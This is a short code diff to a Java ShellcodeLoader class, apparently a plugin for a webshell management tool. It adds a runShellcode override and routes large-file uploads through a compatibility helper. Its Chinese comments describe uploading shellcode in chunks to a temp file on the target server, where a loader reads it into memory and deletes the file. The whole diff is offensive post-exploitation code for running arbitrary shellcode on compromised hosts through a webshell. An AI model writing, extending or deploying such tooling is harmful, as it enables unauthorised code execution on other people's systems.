@@ -84,6 +84,12 @@ public class ShellcodeLoader extends shells.plugins.generic.ShellcodeLoader {
     }
 
     @Override
+    public byte[] runShellcode(ReqParameter reqParameter, String commandLine, byte[] shellcode, int readWaitTime) {
+        return shells.plugins.generic.ShellcodeLoaderCompat.runShellcode(
+                this, this.shellEntity, this.payload, reqParameter, commandLine, shellcode, readWaitTime);
+    }
+
+    @Override
     public void init(ShellEntity shellEntity) {
         super.init(shellEntity);
         if (this.tabbedPane == null || this.shellcodeLoaderPanel == null) {
@@ -219,8 +225,8 @@ public class ShellcodeLoader extends shells.plugins.generic.ShellcodeLoader {
             // C# payload 的 bigFileUpload 是写磁盘文件（mem:// 是 Java payload 的能力），
             // 分片传到临时文件，InlineLoader 读入后自行删除。
             uploadedPath = this.payload.getTempDirectory() + "gsl_" + UUID.randomUUID() + ".bin";
-            boolean uploaded = this.shellEntity.getFrame().getShellFileManager()
-                    .uploadBigFile(uploadedPath, "buf", new ByteArrayInputStream(shellcode));
+            boolean uploaded = shells.plugins.generic.ShellcodeLoaderCompat.uploadBigFile(
+                    this.shellEntity, this.payload, uploadedPath, "buf", shellcode);
             if (!uploaded) {
                 this.payload.deleteFile(uploadedPath);
                 showInlineResult("大文件上传失败: " + uploadedPath);
